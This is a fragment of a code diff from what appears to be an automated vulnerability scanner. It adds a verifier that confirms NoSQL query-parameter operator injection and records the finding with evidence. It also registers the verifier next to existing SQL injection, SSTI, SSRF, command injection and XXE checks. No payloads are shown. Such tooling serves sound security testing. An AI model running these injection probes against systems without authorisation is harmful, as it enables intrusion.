+            )
+            if verdict.get("tier") == evidence_assert.TIER_T3 and verdict.get("passed") is True:
+                att = mk_att(task, method, u_true, None, t_st, t_txt, True, str(verdict.get("reason") or ""), source="deep_verify:nosql_query")
+                att["assert_tier"] = "T3"
+                att["assert_passed"] = True
+                att["assert_supported"] = True
+                att["assert_reason"] = str(verdict.get("reason") or "")
+                attach_att(att, ev_ref=ev_ref, ev_refs=[ev_ref] if ev_ref else [], log_path=lp, audit_line=ln)
+                fnd = l2_primitives._commit_confirmed_finding(
+                    task, [att], attempts_out, attack="type_confusion", endpoint=endpoint, method=method,
+                    title=f"NoSQL 查询参数运算符注入（{qk}）：{endpoint}",
+                    model_evidence=t_txt, request={"method": method, "url": u_true, "body": None},
+                    response_short=t_txt, evidence_ref=ev_ref, evidence_refs=[ev_ref] if ev_ref else [],
+                    source="deep_verify:nosql_query", reason=str(verdict.get("reason") or ""), verdict=verdict,
+                )
+                if fnd is not None:
+                    return fnd
+    return None
+
+
 _DEEP_HANDLERS = {
     "sqli": _verify_sqli,
     "ssti": _verify_ssti,
@@ -1822,6 +2426,7 @@ _DEEP_HANDLERS = {
     "ssrf": _verify_ssrf,
     "cmdi": _verify_cmdi,
     "xxe": _verify_xxe,
+    "type_confusion": _verify_nosql_operator_diff,
 }
 
 
